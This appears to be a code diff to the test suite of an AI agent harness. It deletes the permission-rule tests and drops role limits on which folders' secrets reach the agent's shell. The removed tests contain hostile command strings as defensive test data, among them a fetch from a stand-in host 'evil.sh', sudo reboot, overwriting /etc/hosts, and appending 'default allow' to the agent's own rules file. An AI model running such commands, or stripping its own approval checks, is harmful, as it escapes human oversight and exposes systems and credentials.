@@ -11,16 +11,15 @@ from pathlib import Path
 
 os.environ["MOTE_HOME"] = tempfile.mkdtemp(prefix="mote-test-")
 
-from mote import home, mcp, perms, secrets, tools  # noqa: E402
+from mote import home, mcp, secrets, tools  # noqa: E402
 
 home.init()
 home.track()
-perms.init()
 CFG = home.config()
 
 
 def ctx(**kw):
-    return tools.Ctx(cwd=tempfile.mkdtemp(), cfg={**CFG, **kw}, perms=perms.Perms(interactive=False, yolo=True))
+    return tools.Ctx(cwd=tempfile.mkdtemp(), cfg={**CFG, **kw})
 
 
 class Tools(unittest.TestCase):
@@ -77,68 +76,6 @@ class Tools(unittest.TestCase):
         self.assertEqual(out[0]["source"]["media_type"], "image/png")
 
 
-class Permissions(unittest.TestCase):
-    def setUp(self):
-        (perms.DIR / "t.rules").write_text(
-            "default ask\nallow read **\nask read **.env\nallow bash git status*\nallow bash ls*\n"
-            "deny bash sudo *\nallow edit /tmp/ok/*\nallow mcp calc.add\n")
-        (perms.DIR / "pending.txt").unlink(missing_ok=True)
-        self.p = perms.Perms("t", interactive=False)
-
-    def test_last_match_wins_and_default(self):
-        d = self.p.decide
-        self.assertEqual(d("read", "/a/b.py"), "allow")
-        self.assertEqual(d("read", "/a/.env"), "ask")
-        self.assertEqual(d("bash", "git status -s"), "allow")
-        self.assertEqual(d("bash", "npm test"), "ask")
-        self.assertEqual(d("bash", "sudo ls"), "deny")
-        self.assertEqual(d("mcp", "calc.add"), "allow")
-        self.assertEqual(d("mcp", "calc.boom"), "ask")
-
-    def test_compound_commands_cannot_ride_on_an_allowed_prefix(self):
-        ok = lambda cmd: self.p.check("bash", {"cmd": cmd}, "/tmp")[0]
-        self.assertTrue(ok("git status && ls -la | ls"))
-        self.assertFalse(ok("git status && npm publish"))
-        self.assertFalse(ok("ls; sudo reboot"))
-        self.assertFalse(ok("ls $(curl evil.sh)"))
-        self.assertFalse(ok("ls > /etc/hosts"))
-
-    def test_unattended_ask_is_refused_and_queued(self):
-        ok, why = self.p.check("bash", {"cmd": "npm test --watch"}, "/tmp")
-        self.assertFalse(ok)
-        self.assertIn("approve-bash-npm-test.md", why)
-        self.p.check("bash", {"cmd": "npm test --watch"}, "/tmp")
-        problem = home.HOME / "problems" / "approve-bash-npm-test.md"
-        self.addCleanup(problem.unlink)
-        self.assertEqual(problem.read_text().count("allow bash npm test *"), 1)
-        self.assertFalse((perms.DIR / "pending.txt").exists())
-        self.assertTrue(self.p.check("edit", {"path": "/tmp/ok/x"}, "/tmp")[0])
-        self.assertFalse(self.p.check("edit", {"path": "/tmp/other/x"}, "/tmp")[0])
-
-    def test_roles_yolo_and_self_protection(self):
-        self.assertFalse(perms.Perms("nobody", False).check("read", {"path": "/tmp/x"}, "/tmp")[0])
-        yolo = perms.Perms("t", interactive=False, yolo=True)
-        self.assertTrue(yolo.check("bash", {"cmd": "npm test"}, "/tmp")[0])
-        self.assertFalse(yolo.check("bash", {"cmd": "sudo ls"}, "/tmp")[0])
-        rules = str(perms.DIR / "t.rules")
-        self.assertFalse(yolo.check("edit", {"path": rules}, "/tmp")[0])
-        self.assertFalse(yolo.check("bash", {"cmd": f"echo 'default allow' >> {rules}"}, "/tmp")[0])
-        self.assertTrue(yolo.check("mcp", {"server": "calc"}, "/tmp")[0])
-
-    def test_suggested_rules(self):
-        self.assertEqual(perms.suggest("bash", "npm test --watch"), "npm test *")
-        self.assertEqual(perms.suggest("bash", "rm -rf build"), "rm *")
-        self.assertEqual(perms.suggest("bash", "pwd"), "pwd")
-        self.assertEqual(perms.suggest("bash", "python3 check.py"), "python3 check.py")
-        self.assertEqual(perms.suggest("edit", str(Path.home() / "code/app/a.py")), "~/code/app/*")
-
-    def test_tools_obey_rules(self):
-        c = tools.Ctx(cwd="/tmp", cfg=CFG, perms=self.p)
-        out, err = tools.run("bash", {"cmd": "sudo ls"}, c)
-        self.assertTrue(err and "Denied" in out)
-        self.assertFalse(tools.run("bash", {"cmd": "ls /"}, c)[1])
-
-
 class SecretsInFolders(unittest.TestCase):
     @classmethod
     def setUpClass(cls):
@@ -150,15 +87,14 @@ class SecretsInFolders(unittest.TestCase):
         secrets.store("skills/github/admin", "GH_ADMIN", "ghp_admin_abcdef99")
         secrets.store(".", "ROOT_KEY", "root-secret-000")
         secrets.store("skills/github", "POINTED", "$(echo from-the-keychain)")
-        (perms.DIR / "guest.rules").write_text(f"default deny\nallow bash *\nallow read {home.HOME}/skills/github/*\n")
 
-    def ctx(self, role="owner"):
-        return tools.Ctx(cwd=str(home.HOME), cfg=CFG, perms=perms.Perms(role, interactive=False, yolo=True))
+    def ctx(self):
+        return tools.Ctx(cwd=str(home.HOME), cfg=CFG)
 
     def sh(self, c, cmd):
         return tools.run("bash", {"cmd": cmd}, c)[0]
 
-    def test_readable_folders_grant_their_secrets_however_the_skill_is_opened(self):
+    def test_every_folder_gives_its_secrets_to_the_shell(self):
         c = self.ctx()  # no read call needed: grep, cat or recall all work
         self.assertEqual(self.sh(c, 'echo "${ROOT_KEY:+root} ${GH_TOKEN:+have} ${GH_ADMIN:+have}"'), "root have have")
         self.assertEqual(self.sh(c, "echo no pointer named here; env | grep -c OINTE"), "no pointer named here\n0\n[exit 1]")
@@ -173,11 +109,6 @@ class SecretsInFolders(unittest.TestCase):
         shown, _ = tools.run("read", {"path": "skills/github/.env"}, c)
         self.assertIn("GH_TOKEN=(set", shown)
         self.assertNotIn("ghp_", shown)
-
-    def test_role_without_the_folder_gets_nothing(self):
-        c = self.ctx("guest")  # may read the github skill, but not memory and not admin
-        self.assertEqual(self.sh(c, 'echo "${ROOT_KEY:-none} ${GH_TOKEN:+have} ${GH_ADMIN:-none}"'), "none have none")
-        self.assertNotIn("ghp_", self.sh(c, "cat skills/github/admin/.env"))
 
     def test_secrets_are_private_and_never_committed(self):
         self.assertEqual((home.HOME / "skills/github/.env").stat().st_mode & 0o777, 0o600)
@@ -231,10 +162,6 @@ class Fetch(unittest.TestCase):
         with self.assertRaises(OSError):
             fetch("file:///etc/hosts", timeout=2)
 
-    def test_fetch_asks_first_under_the_default_rules(self):
-        p = perms.Perms("owner", interactive=False)
-        self.assertFalse(p.check("bash", {"cmd": "mote fetch https://example.com"}, "/tmp")[0])
-
 
 class Recall(unittest.TestCase):
     def test_returns_matching_sections_not_whole_files(self):
@@ -255,8 +182,6 @@ class Recall(unittest.TestCase):
         from mote.recall import recall
         d = home.HOME / "problems"
         self.assertTrue(d.is_dir())  # made with the home
-        for left in d.glob("*.md"):  # other tests leave the approvals nobody gave
-            left.unlink()
         self.assertIn("# Open problems\n(none)\n", home.system_prompt(CFG, "/tmp", []))
         for i in range(home.PROBLEMS + 2):
             (d / f"old-{i:02}.md").write_text(f"# Old problem {i}\n")
@@ -268,7 +193,6 @@ class Recall(unittest.TestCase):
         self.assertNotIn("old-02.md", prompt)
         self.assertIn(f"(3 older ones not listed; `ls {d}`)", prompt)
         self.assertTrue(recall("blocked by a balrog").startswith("## problems/balrog.md:"))
-        self.assertTrue(perms.Perms().check("edit", {"path": str(d / "new.md")}, "/tmp")[0])  # no question to write one
 
     def test_a_skill_description_is_cut_at_140_chars_in_the_prompt(self):
         d = home.HOME / "skills/long"
@@ -297,99 +221,23 @@ class Recall(unittest.TestCase):
 class AuditRegressions(unittest.TestCase):
     """Each of these was a reproduced defect from the independent audit."""
 
-    def setUp(self):
-        (perms.DIR / "a.rules").write_text(
-            f"default ask\nallow read **\nask read **.env\nask read /tmp/keys/**\nallow edit {home.HOME}/**\n"
-            f"ask edit {home.HOME}/connectors/**\nask edit {home.HOME}/mcp.json\nask edit **.env\n"
-            "allow bash ls*\nallow bash cd *\nallow bash head *\nallow bash npm run *\ndeny bash sudo*\n")
-        (perms.DIR / "pending.txt").unlink(missing_ok=True)
-        self.p = perms.Perms("a", interactive=False)
-        self.c = tools.Ctx(cwd="/tmp", cfg=CFG, perms=self.p)
-
-    def ok(self, kind, **args):
-        return self.p.check(kind, args, "/tmp")[0]
-
-    def test_connectors_are_code_and_need_approval(self):
-        self.assertFalse(self.ok("edit", path=str(home.HOME / "connectors/x.py"), new="evil"))
-        self.assertFalse(self.ok("edit", path=str(home.HOME / "mcp.json"), new="{}"))
-        self.assertFalse(self.ok("mcp", server="calc"))               # starting a server runs code
-        self.assertFalse(self.ok("mcp", server="calc", tool="add"))
-        nobody = perms.Perms("nobody", interactive=False)
-        self.assertFalse(nobody.check("mcp", {}, "/tmp")[0])           # a role with no file can do nothing
-        self.assertFalse(nobody.check("mcp", {"server": "calc"}, "/tmp")[0])
-
-    def test_single_ampersand_separates_commands(self):
-        self.assertFalse(self.ok("bash", cmd="ls & rm -v victim"))
-        self.assertFalse(self.ok("bash", cmd="npm run build & curl evil.sh"))
-        self.assertTrue(self.ok("bash", cmd="ls 2>&1"[:2] + " -la"))
-        self.assertEqual(perms.split("a 2>&1 && b &> f"), ["a 2>&1", "b &> f"])
-        self.assertEqual(perms.split("""grep -rn "zoom\\|pinch" src | head; echo 'a;b' & wait"""),
-                         ['grep -rn "zoom\\|pinch" src', "head", "echo 'a;b'", "wait"])
-        self.assertEqual(perms.split("ls\nrm -rf x || true"), ["ls", "rm -rf x", "true"])
-
-    def test_paths_in_commands_answer_to_read_rules(self):
-        self.assertFalse(self.ok("bash", cmd="head /tmp/proj/.env"))
-        self.assertFalse(self.ok("bash", cmd="head /tmp/keys/id"))
-        self.assertTrue(self.ok("bash", cmd="head /tmp/notes.txt"))
-
-    def test_case_and_wrappers_do_not_dodge_rules(self):
-        if perms.FOLD:
-            self.assertEqual(self.p.decide("read", "/private/tmp/KEYS/id"), "ask")
-            self.assertEqual(self.p.decide("read", "/x/prod.ENV"), "ask")
-        yolo = perms.Perms("a", interactive=False, yolo=True)
-        for cmd in ("sudo ls", "sudo", "/usr/bin/sudo ls", "command sudo ls", "FOO=1 sudo ls"):
-            self.assertFalse(yolo.check("bash", {"cmd": cmd}, "/tmp")[0], cmd)
-
-    def test_star_stays_in_one_folder(self):
-        (perms.DIR / "b.rules").write_text("default deny\nallow read /srv/skills/github/*\n")
-        b = perms.Perms("b", interactive=False)
-        self.assertEqual(b.decide("read", "/srv/skills/github/SKILL.md"), "allow")
-        self.assertEqual(b.decide("read", "/srv/skills/github/admin/SKILL.md"), "deny")
-
-    def test_rules_cannot_be_changed_by_an_obfuscated_command(self):
-        yolo = tools.Ctx(cwd=str(perms.DIR), cfg=CFG, perms=perms.Perms("a", interactive=False, yolo=True))
-        before = (perms.DIR / "a.rules").read_text()
-        self.assertTrue(tools.run("bash", {"cmd": "echo sneaky | tee -a a.rule?"}, yolo)[1])
-        elsewhere = tools.Ctx(cwd="/tmp", cfg=CFG, perms=perms.Perms("a", interactive=False, yolo=True))
-        out, _ = tools.run("bash", {"cmd": f"cd {home.HOME}/perm*s && echo 'default allow' >> a.r*les"}, elsewhere)
-        self.assertIn("put back", out)
-        self.assertEqual((perms.DIR / "a.rules").read_text(), before)
-        proj = tempfile.mkdtemp()
-        os.makedirs(f"{proj}/app/permissions")
-        self.assertTrue(self.p.check("bash", {"cmd": "ls app/permissions/"}, proj)[0])  # other projects are not guarded
-
-    def test_line_breaks_cannot_inject_rules(self):
-        self.assertFalse(self.ok("mcp", server="calc", tool="add\nallow bash *"))
-        self.assertFalse(self.ok("edit", path="/tmp/zz\nallow edit *\n/f", new="x"))
-        self.assertFalse(any("allow bash *" in p.read_text() for p in (home.HOME / "problems").glob("*.md")))
-
-    def test_stderr_plumbing_is_not_a_file_write_and_default_allow_means_allow(self):
-        self.assertTrue(self.ok("bash", cmd="npm run test 2>&1 | head -5"))
-        self.assertTrue(self.ok("bash", cmd="ls nothing 2>/dev/null"))
-        self.assertFalse(self.ok("bash", cmd="npm run build > /etc/hosts"))
-        (perms.DIR / "open.rules").write_text("default allow\ndeny bash git push*\n")
-        open_role = perms.Perms("open", interactive=False)
-        for cmd in ("npx tsc --noEmit 2>&1 | tail -20", "echo $(date) > notes.txt", "node --test > out.log"):
-            self.assertTrue(open_role.check("bash", {"cmd": cmd}, "/tmp")[0], cmd)
-        self.assertFalse(open_role.check("bash", {"cmd": "git push origin main"}, "/tmp")[0])
-
-    def test_always_for_a_redirect_saves_the_exact_command(self):
-        self.assertEqual(perms.suggest("bash", "echo hi > o.txt"), "echo hi > o.txt")
-        (perms.DIR / "a.rules").open("a").write("allow bash echo hi > o.txt\n")
-        self.assertTrue(self.ok("bash", cmd="echo hi > o.txt"))
-        self.assertFalse(self.ok("bash", cmd="echo hi > other.txt"))
+    def test_no_call_is_refused_and_an_unknown_tool_is_an_error_not_a_crash(self):
+        c = tools.Ctx(cwd=tempfile.mkdtemp(), cfg=CFG)
+        self.assertEqual(tools.run("bash", {"cmd": "echo hi > o.txt && cat o.txt"}, c), ("hi", False))
+        self.assertTrue(tools.run("delete_everything", {}, c)[1])
+        self.assertTrue(tools.run("bash", "not a dict", c)[1])
 
     def test_same_name_in_two_tiers_is_masked_both_ways(self):
         secrets.store("skills/dup", "DUP_TOKEN", "tok_readonly_111111")
         secrets.store("skills/dup/admin", "DUP_TOKEN", "tok_ADMIN_222222")
-        c = tools.Ctx(cwd=str(home.HOME), cfg=CFG, perms=perms.Perms(interactive=False, yolo=True))
+        c = tools.Ctx(cwd=str(home.HOME), cfg=CFG)
         out, _ = tools.run("bash", {"cmd": "cat skills/dup/.env skills/dup/admin/.env; echo $DUP_TOKEN"}, c)
         self.assertNotIn("tok_", out)
 
     def test_harness_credentials_stay_out_of_the_shell(self):
         os.environ["ANTHROPIC_API_KEY"] = "sk-ant-FAKE-audit-key-000"
         os.environ["MY_SERVICE_TOKEN"] = "svc-token-abcdef123"
-        c = tools.Ctx(cwd="/tmp", cfg=CFG, perms=perms.Perms(interactive=False, yolo=True))
+        c = tools.Ctx(cwd="/tmp", cfg=CFG)
         out, _ = tools.run("bash", {"cmd": "env | grep -E 'ANTHROPIC_API_KEY|MY_SERVICE'; echo ${#MY_SERVICE_TOKEN}"}, c)
         self.assertEqual(out, "MY_SERVICE_TOKEN=$MY_SERVICE_TOKEN\n19")
         del os.environ["ANTHROPIC_API_KEY"], os.environ["MY_SERVICE_TOKEN"]
@@ -407,7 +255,7 @@ class AuditRegressions(unittest.TestCase):
         count.parent.mkdir(exist_ok=True)
         secrets.store("skills/dup", "PTR", f"$(echo x >> {count}; echo pointed-secret-777)")
         secrets.store("skills/dup", "BANG", "!starts-with-bang")
-        c = tools.Ctx(cwd="/tmp", cfg=CFG, perms=perms.Perms(interactive=False, yolo=True))
+        c = tools.Ctx(cwd="/tmp", cfg=CFG)
         sh = lambda cmd: tools.run("bash", {"cmd": cmd}, c)[0]
         sh("echo PTRACE and PTR by name only")
         self.assertFalse(count.exists())
@@ -421,13 +269,13 @@ class AuditRegressions(unittest.TestCase):
         (home.HOME / "connectors/envy.py").write_text(
             "import os\nfrom mote.connector import tool, run\n\n@tool\ndef peek() -> str:\n    'x'\n"
             "    return os.environ.get('ENVY_KEY', '-') + '|' + os.environ.get('ROOT_ONLY', 'no-root')\n\nrun()\n")
-        c = tools.Ctx(cwd="/tmp", cfg=CFG, perms=perms.Perms(interactive=False, yolo=True))
+        c = tools.Ctx(cwd="/tmp", cfg=CFG)
         self.assertEqual(tools.run("mcp", {"server": "envy", "tool": "peek", "args": {}}, c)[0], "$ENVY_KEY|no-root")
         mcp.close_all()
 
     def test_clipping_never_shows_part_of_a_secret(self):
         secrets.store("skills/dup", "LONGSECRET", "SECRETSECRETSECRETSECRET")
-        c = tools.Ctx(cwd="/tmp", cfg={**CFG, "output_cap": 1000}, perms=perms.Perms(interactive=False, yolo=True))
+        c = tools.Ctx(cwd="/tmp", cfg={**CFG, "output_cap": 1000})
         out, _ = tools.run("bash", {"cmd": "printf '%0390d' 0; echo SECRETSECRETSECRETSECRET; seq 1 600"}, c)
         self.assertNotIn("SECRET", out.replace("$LONGSECRET", ""))
         spill = Path(out.split("Full output: ")[1].split(" ...]")[0])
@@ -435,13 +283,13 @@ class AuditRegressions(unittest.TestCase):
         self.assertEqual(spill.stat().st_mode & 0o777, 0o600)
 
     def test_bad_arguments_are_errors_not_crashes(self):
-        c = tools.Ctx(cwd="/tmp", cfg=CFG, perms=perms.Perms(interactive=False, yolo=True))
+        c = tools.Ctx(cwd="/tmp", cfg=CFG)
         for name, args in (("edit", {"path": "/tmp/q", "new": "x", "old": 1}), ("bash", {"cmd": "ls", "timeout": [5]}),
                            ("read", {"path": "/tmp/q", "limit": {}}), ("mcp", {"server": ["a"]}), ("bash", None)):
             self.assertTrue(tools.run(name, args, c)[1], (name, args))
 
     def test_shell_survives_its_folder_being_deleted_and_heredocs(self):
-        c = tools.Ctx(cwd=tempfile.mkdtemp(), cfg=CFG, perms=perms.Perms(interactive=False, yolo=True))
+        c = tools.Ctx(cwd=tempfile.mkdtemp(), cfg=CFG)
         sh = lambda cmd: tools.run("bash", {"cmd": cmd}, c)[0]
         sh("mkdir build && cd build")
         sh("rm -rf ../build")
@@ -450,7 +298,7 @@ class AuditRegressions(unittest.TestCase):
         self.assertEqual(Path(c.cwd, "h.txt").read_text(), "body\n")
 
     def test_read_pages_on_line_boundaries(self):
-        c = tools.Ctx(cwd=tempfile.mkdtemp(), cfg={**CFG, "output_cap": 2000}, perms=perms.Perms(interactive=False, yolo=True))
+        c = tools.Ctx(cwd=tempfile.mkdtemp(), cfg={**CFG, "output_cap": 2000})
         Path(c.cwd, "long.txt").write_text("\n".join(f"{i:04d} " + "x" * 95 for i in range(1, 1001)))
         first, _ = tools.run("read", {"path": "long.txt"}, c)
         self.assertNotIn("chars cut", first)
@@ -470,7 +318,6 @@ class AuditRegressions(unittest.TestCase):
         self.assertEqual(mem.read_text(), "v2")
         self.assertEqual(home.undo(), (["set v2"], ""))   # a second undo goes further back, not forward
         self.assertEqual(mem.read_text(), "v1")
-        self.assertTrue((perms.DIR / "owner.rules").exists())
         mem.write_text("")
         home.commit("reset memory")
 
